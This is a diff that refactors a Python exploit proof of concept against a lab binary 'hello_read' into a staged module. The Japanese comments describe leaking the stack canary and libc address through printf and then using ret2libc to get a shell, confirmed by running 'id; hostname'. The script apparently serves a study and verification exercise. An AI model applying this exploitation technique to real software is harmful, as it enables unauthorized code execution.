@@ -1,4 +1,5 @@
-#!/usr/bin/env python3
+"""exploit_read.py の段階。"""
+from .common import *  # noqa: F401,F403
 # -*- coding: utf-8 -*-
 """
 hello_read (scanf の代わりに read(0,buf,512) を使った版) に対する PoC。
@@ -26,18 +27,9 @@ printf("%s") が buf の先（カナリア・saved RIP=libc）まで読み出し
 「メモリ破壊バグは同じでも、入力 API を read にしただけで leak 口が開く」例。
 学習・検証目的のみ。
 """
-import os
-import pty
-import select
-import subprocess
-import termios
-import time
 
-from pwn import *
 
-from x64qemu import argv, binary, libc_base, libc_elf, libc_for, spawn
 
-context.clear(arch="amd64", os="linux", log_level="info")
 
 BIN = "hello_read"
 OFF_CANARY = 264
@@ -46,36 +38,8 @@ OFF_RIP = 280
 BAD = b"\n\x04"                  # canonical PTY: 行終端(NL) と VEOF だけ避ければよい
 
 
-def _set_tty(fd):
-    iflag, oflag, cflag, lflag, isp, osp, cc = termios.tcgetattr(fd)
-    iflag &= ~(termios.IXON | termios.IXOFF | termios.ICRNL | termios.INLCR
-               | termios.ISTRIP | termios.IGNCR)
-    oflag &= ~termios.OPOST
-    lflag &= ~(termios.ECHO | termios.ECHOE | termios.ECHOK | termios.ECHONL
-               | termios.ISIG | termios.IEXTEN)
-    lflag |= termios.ICANON
-    cc = list(cc)
-    for k in (termios.VERASE, termios.VKILL, termios.VWERASE, termios.VREPRINT,
-              termios.VLNEXT, termios.VINTR, termios.VQUIT, termios.VSUSP):
-        cc[k] = b"\x00"
-    cc[termios.VEOF] = b"\x04"
-    termios.tcsetattr(fd, termios.TCSANOW, [iflag, oflag, cflag, lflag, isp, osp, cc])
 
 
-def _read_for(fd, t=0.4):
-    out, end = b"", time.time() + t
-    while time.time() < end:
-        r, _, _ = select.select([fd], [], [], 0.05)
-        if r:
-            try:
-                d = os.read(fd, 4096)
-            except OSError:
-                break
-            if not d:
-                break
-            out += d
-            end = time.time() + t
-    return out
 
 
 def _send_chunk(mfd, data):
@@ -84,12 +48,12 @@ def _send_chunk(mfd, data):
     time.sleep(0.1)
     os.write(mfd, b"\x04")        # VEOF: 溜まった data を read に渡す(EOF にはならない)
     time.sleep(0.1)
-    return _read_for(mfd).split(b"\n")[0]
+    return read_for(mfd).split(b"\n")[0]
 
 
 def attempt(libc):
     m, s = pty.openpty()
-    _set_tty(s)
+    set_tty(s)
     p = subprocess.Popen(argv(BIN), stdin=s, stdout=s, stderr=s, close_fds=True)
 
     # 1) カナリア leak: buf[264]=LSB を 'B' で上書き、後続 7 バイト(canary[1..7])を漏らす
@@ -127,14 +91,14 @@ def attempt(libc):
     time.sleep(0.1)
     os.write(m, b"\x04")              # payload を read に渡す（echo は canary LSB=00 で停止）
     time.sleep(0.1)
-    _read_for(m, 0.2)
+    read_for(m, 0.2)
     os.write(m, b"\x04")             # 次の read を EOF に → ループ脱出 → main ret → ret2libc
     time.sleep(0.3)
 
     # 4) 対話シェル
     os.write(m, b"id; hostname; echo PWNED_READ_NOFMT\n")
     time.sleep(0.4)
-    out = _read_for(m, 0.6)
+    out = read_for(m, 0.6)
     p.kill(); os.close(m); os.close(s)
 
     if b"PWNED_READ_NOFMT" in out or b"uid=" in out:
@@ -158,5 +122,19 @@ def main():
     log.error("失敗しました")
 
 
-if __name__ == "__main__":
-    main()
+def run() -> bool:
+    """段階を実行して成否だけを返す（CLI が RESULT 行を出す）。
+
+    旧スクリプトの `main()` は「成功なら return 0 / 失敗なら return 1」のもの、
+    何も返さず print で終わるもの、`sys.exit(0/1)` で終わるものが混在しているので、
+    3つとも同じ意味に畳む（None は成功、SystemExit はそのコード）。
+    """
+    try:
+        rc = main()
+    except SystemExit as e:
+        rc = e.code if isinstance(e.code, int) else (0 if e.code is None else 1)
+    if rc is None:            # print だけで終わる段階は成功扱い
+        return True
+    if isinstance(rc, bool):  # True/False を返す段階（mprotect）
+        return rc
+    return rc == 0            # 0/1 を返す段階
